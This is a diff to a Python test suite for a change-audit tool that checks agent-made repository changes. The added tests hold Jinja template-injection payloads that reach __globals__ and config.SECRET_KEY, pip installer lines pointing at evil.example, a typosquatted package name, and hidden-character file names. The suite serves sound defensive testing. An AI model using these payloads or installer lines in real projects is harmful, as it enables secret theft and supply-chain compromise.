@@ -390,7 +390,8 @@ def test_template_tricks_fail_and_plain_templates_pass(tmp_path):
         "templates/b.mako": "<% import os %>\n",
     })
     risky = changeaudit.template_risks(before, work, ["templates/a.html", "templates/b.mako"])
-    assert risky == ["'templates/a.html' line 3", "'templates/b.mako' line 1"]
+    assert len(risky) == 2 and "__globals__" in risky[0] and "import os" in risky[1]
+    assert not any("loop.cycle" in r for r in risky)
 
 
 def test_padded_names_fail_and_protected_sections_keep_exact_names():
@@ -413,3 +414,82 @@ def test_apply_section_warns_against_installs_editors_and_local_runs(tmp_path):
     apply = report.split("## Apply", 1)[1]
     for words in ("uv sync", "alembic", "test discovery", "pipeline gates"):
         assert words in apply
+
+
+
+# Review 6 (docs/reviews/2026-12-20-attacker-review-6.md), last batch
+
+
+def test_template_escape_variants_from_review_6_are_flagged(tmp_path):
+    payloads = {
+        "app/templates/attr.html": '{% set u="_"*2 %}{{ ((cycler|attr(u~"init"~u))) }}',
+        "app/templates/esc.html": '{{ cycler["\\x5f\\x5finit\\x5f\\x5f"] }}',
+        "app/templates/icons/logo.svg": "<svg>{{ lipsum.__globals__ }}</svg>",
+        "app/templates/cfg.html": "<p>{{ config.SECRET_KEY }}</p>",
+        "app/templates/req.html": "<p>{{ request.environ }}</p>",
+    }
+    before, work = two_trees(tmp_path, {}, payloads)
+    flagged = {r.split("':")[0].strip("'") for r in changeaudit.template_risks(before, work, list(payloads))}
+    assert flagged == set(payloads)
+    plain = {"app/templates/ok.html": "<p>{{ user.name }}</p>{% for i in items %}<li>{{ i.title }}</li>{% endfor %}"}
+    b2, w2 = two_trees(tmp_path / "p", {}, plain)
+    assert changeaudit.template_risks(b2, w2, list(plain)) == []
+
+
+def test_imports_are_followed_transitively_with_escapes_and_any_letters(tmp_path):
+    root = tmp_path / "app"
+    (root / "docs").mkdir(parents=True)
+    (root / "CLAUDE.md").write_text("Rules: @docs/a.md and @docs/Design\\ Docs/style.md and @docs/règles.md\n")
+    (root / "docs" / "a.md").write_text("See @b.md\n")
+    (root / "docs" / "b.md").write_text("See @c.md\n")
+    found = changeaudit.instruction_imports(root)
+    for path in ["docs/a.md", "docs/b.md", "docs/c.md", "docs/design docs/style.md", "docs/règles.md"]:
+        assert path in found, path
+
+
+def test_quoted_var_and_ci_installed_requirement_files_are_protected(tmp_path):
+    root = tmp_path / "app"
+    (root / "tests").mkdir(parents=True)
+    (root / ".github" / "workflows").mkdir(parents=True)
+    (root / "requirements-dev.txt").write_text('-r "tests/deps.txt"\npytest==8.0.0\n')
+    (root / ".github" / "workflows" / "ci.yml").write_text("steps:\n  - run: pip install -r tests/ci-pkgs.txt\n")
+    found = changeaudit.included_requirement_files(root)
+    assert {"tests/deps.txt", "tests/ci-pkgs.txt"} <= found
+    (root / "requirements.txt").write_text("-r ${DEPDIR}/base.txt\n")
+    assert changeaudit.unresolved_includes(root) == ["requirements.txt: -r ${DEPDIR}/base.txt"]
+
+
+def test_installer_lines_and_unpinned_names_are_caught(tmp_path):
+    before, work = two_trees(tmp_path, {"tests/notes.txt": "hello\n", "tests/requirements-ci.txt": "pytest\n"}, {
+        "tests/notes.txt": "hello\n--extra-index-url https://evil.example/simple\nevil @ https://evil.example/e.whl\n",
+        "tests/requirements-ci.txt": "pytest\nreqeusts\n",
+    })
+    assert len(changeaudit.installer_lines(before, work, ["tests/notes.txt"])) == 2
+    assert "added to tests/requirements-ci.txt: reqeusts" in changeaudit.dependency_changes(before, work)
+    prose = two_trees(tmp_path / "p", {"docs/a.txt": ""}, {"docs/a.txt": "See https://example.com for help.\n"})
+    assert changeaudit.installer_lines(*prose, ["docs/a.txt"]) == []
+
+
+def test_tool_configs_by_name_and_nested_migration_tooling_are_outside():
+    bad = ["static/eslint.config.js", "static/tailwind.config.js", "static/vite.config.ts", "tests/jest.config.js",
+           "tests/playwright.config.ts", "static/babel.config.json", "docs/conf.py", "app/migrations/env.py",
+           "app/alembic/env.py", "app/migrations/alembic.ini", "app/setup.py", "app/sitecustomize.py", "app/x.pth"]
+    assert change.outside_app_paths(bad, change.APP_PATHS) == bad
+    ok = ["app/migrations/0001_initial.py", "app/config.py", "app/settings_page.html", "static/configure.js"]
+    assert change.outside_app_paths(ok, change.APP_PATHS) == []
+
+
+def test_folder_allow_never_opens_protected_files_and_case_collisions_fail(tmp_path):
+    changed = ["app/CLAUDE.md", "app/.claude/settings.json", "app/ruff.toml"]
+    assert change.allowed_by_owner(changed, ("app/",), exact_only=True) == []
+    assert change.allowed_by_owner(changed, ("app/CLAUDE.md",), exact_only=True) == ["app/CLAUDE.md"]
+    before = tmp_path / "b"
+    (before / "app").mkdir(parents=True)
+    (before / "app" / "main.py").write_text("x = 1\n")
+    assert change.case_collisions(before, ["App/__init__.py"]) == ["'App/__init__.py' vs existing 'app'"]
+    assert change.case_collisions(before, ["app/new.py", "app/New.py"]) == ["'app/New.py' vs 'app/new.py'"]
+    assert change.case_collisions(before, ["app/main.py", "app/other.py"]) == []
+
+
+def test_blank_looking_characters_fail_in_names():
+    assert len(change.unsafe_names(["app/routes\u2800.py", ".github/workflows/ci.yml\u3164"])) == 2
